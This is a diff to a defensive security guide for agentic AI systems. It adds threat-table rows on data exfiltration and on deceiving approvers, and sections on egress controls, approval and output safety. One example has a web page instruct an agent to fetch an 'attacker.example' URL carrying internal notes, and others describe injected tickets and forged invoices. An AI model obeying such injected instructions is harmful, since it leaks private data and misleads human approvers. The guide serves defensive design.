@@ -10,6 +10,8 @@ Threats and controls for agentic systems. Every production architecture addresse
 | Indirect prompt injection | Instructions hidden in content the agent reads: web pages, emails, documents, tool results, other agents' output. | A support ticket containing text telling the agent to issue a refund. |
 | Unauthorized tool execution | The agent calls a tool the user should not be able to trigger, or with arguments outside policy. | Refunding an order that belongs to another customer. |
 | Data exposure | Sensitive data leaks through responses, logs, tool calls or retrieval. | Retrieval returns documents the user is not allowed to see. |
+| Data exfiltration via outbound requests | Untrusted content makes the agent send private data out through any channel that reaches outside the system: URL fetches, search queries, webhooks, emails, or links and images rendered in an answer. Read-only tools can leak data this way. | A web page tells the agent to fetch `https://attacker.example/?q=` followed by internal notes it has read. |
+| Approver deception | Injected text shapes the action arguments or the explanation a human approver sees, so a harmful action looks legitimate. | A forged invoice gives a plausible justification for changing the payee's bank account. |
 | Credential compromise | Secrets reach the model's context, logs or outputs. | An API key echoed in an error message. |
 | Excessive agency | The agent has more permissions than its task needs. | A reporting agent with write access to production databases. |
 | Resource abuse | Loops or adversarial input drive unbounded cost. | Recursive delegation without depth limits. |
@@ -27,6 +29,17 @@ The model is not a security boundary. Prompts express intent; code enforces poli
 - Constrain what injected instructions could achieve: least-privilege tools and approval gates limit the damage of a successful injection.
 - For high-risk flows, consider a split design: the component that reads untrusted content cannot call sensitive tools, and the component that calls tools only receives validated, structured data.
 - Test with injection cases in the evaluation suite.
+
+### Outbound Requests (Egress)
+
+Never combine these three in one context without controls: access to private data, exposure to untrusted content, and any tool or output that can send data outside the system. If all three are present, a single injected instruction can exfiltrate data.
+
+Controls, strongest first:
+
+- **Split the design**: the component that reads untrusted content has no access to private data, or the component with private data never sees untrusted content.
+- **Restrict egress**: fetch only URLs returned by a trusted search or listed in an allow-list; never let the model construct URLs or query strings that carry data.
+- **Sanitize rendered output**: restrict links and images in answers to approved domains, so data cannot leak through URLs the user's client loads.
+- **Require approval** for outbound messages that include private data.
 
 ### Tool Authorization
 
@@ -69,7 +82,15 @@ Require human approval for actions that are:
 - Affecting other people's data or access.
 - Outside the agent's normal pattern of behavior.
 
-The approval request shows exactly what will happen, with which arguments. Approval is per action, not standing.
+The approval request shows exactly what will happen, with which arguments, and marks which values came from untrusted content, so the approver judges the action rather than the model's explanation of it.
+
+Approval is per action by default. A standing pre-approval is acceptable only as a policy envelope enforced in code (amount caps, eligibility rules, rate limits) that an accountable owner has approved; actions outside the envelope still need per-action approval.
+
+### Output Safety
+
+- Check outputs for personal data, secrets and policy violations before they reach users or external systems, using deterministic detectors where possible.
+- Add content moderation where the product's users or domain require it.
+- Use a recognized checklist such as the OWASP Top 10 for LLM Applications to find threats this list does not cover.
 
 ### Resource Limits
 
@@ -81,6 +102,7 @@ Enforce budgets for tokens, cost, iterations, delegation depth and time in code.
 - [ ] Authorization checks implemented in code for every tool.
 - [ ] No credentials in prompts, memory or logs.
 - [ ] Untrusted content sources identified and labeled.
+- [ ] No context combines private data, untrusted content and egress without controls.
 - [ ] Human approval defined for sensitive actions.
 - [ ] Budgets and limits enforced in code.
 - [ ] Injection and authorization test cases in the evaluation suite.
